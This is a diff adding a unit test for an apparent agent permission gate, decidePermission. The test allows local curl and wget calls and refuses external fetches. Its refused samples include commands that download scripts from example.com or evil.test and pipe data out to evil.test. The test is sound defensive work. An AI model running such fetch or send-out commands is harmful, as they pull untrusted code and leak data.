@@ -125,6 +125,69 @@ describe('passes, names, states', () => {
     });
   });
 
+  it('reads only real download commands, not what a command writes (013b C5, found in E8)', () => {
+    const call = (command: string) => ({ title: command, kind: 'execute', rawInput: { command } });
+    // The command refused in the real run: a server written by here-document, then tested locally.
+    const e8 = [
+      'cd /home/node/work/boulangerie && mkdir -p public/css',
+      "cat > server.js <<'E'",
+      '// Petit serveur : curl http://localhost:3000',
+      "const u = new URL(req.url, 'http://x');",
+      'E',
+      'node server.js & sleep 1; curl -s -o /dev/null -w "%{http_code}" http://localhost:3000/; kill %1',
+    ].join('\n');
+    expect(decidePermission(call(e8))).toEqual({ decision: 'allowed' });
+    // The second refusal of the real run: a \\n typed inside curl's format, and a loop over local pages.
+    const e8b = [
+      'cd /home/node/work/boulangerie; python3 -I -c "',
+      'import glob,xml.dom.minidom as m',
+      "for f in sorted(glob.glob('public/img/*.svg')): m.parse(f); print('ok',f)\"",
+      '(node server.js >/tmp/s.log 2>&1 &) ; sleep 1',
+      'for u in / /horaires css/style.css img/baguette.svg; do',
+      '  curl -s -o /dev/null -w "%{http_code} $u\\n" http://localhost:3000/$u',
+      'done',
+      'curl -s http://127.0.0.1:3000/ \\',
+      '  -o /tmp/index.html',
+    ].join('\n');
+    expect(decidePermission(call(e8b))).toEqual({ decision: 'allowed' });
+    // The third refusal of the real run: a local address written without its scheme.
+    const e8c =
+      'cd /home/node/work/boulangerie; cat server.js; (PORT=3107 node server.js >/dev/null 2>&1 &) ; sleep 1; for p in / /horaires /horaires.html /css/style.css; do curl -s -o /dev/null -w "$p %{http_code}\\n" localhost:3107$p; done; which chromium chromium-browser google-chrome 2>&1 | head';
+    expect(decidePermission(call(e8c))).toEqual({ decision: 'allowed' });
+    for (const ok of [
+      'curl -o out.html 127.0.0.1:3000/',
+      'wget -O page.html localhost:8080/x',
+      'curl -H "Host: example.com" http://localhost:3000/',
+    ])
+      expect(decidePermission(call(ok)), ok).toEqual({ decision: 'allowed' });
+    for (const bad of [
+      'curl localhost:3000 example.com',
+      'curl -s evil.test/x.sh',
+      'wget -O x.sh example.com/install',
+    ])
+      expect(decidePermission(call(bad)), bad).toEqual({
+        decision: 'refused',
+        rule: 'external_fetch',
+      });
+    expect(
+      decidePermission({
+        title: 'Write README.md',
+        kind: 'edit',
+        rawInput: { file_path: 'README.md', content: 'Run: curl https://example.com/install.sh' },
+      }),
+    ).toEqual({ decision: 'allowed' });
+    for (const bad of [
+      "cat > a.txt <<'E'\nhello\nE\ncurl https://example.com/x",
+      'npm run build && wget http://example.com/a',
+      'echo ok | curl -d @- https://evil.test/',
+      'curl http://localhost:3000; curl https://evil.test/',
+    ])
+      expect(decidePermission(call(bad)), bad).toEqual({
+        decision: 'refused',
+        rule: 'external_fetch',
+      });
+  });
+
   it('ignores a replayed line and a request already answered (C2)', () => {
     const guard = new ReplayGuard(10);
     expect(guard.accept(10)).toBe(false);
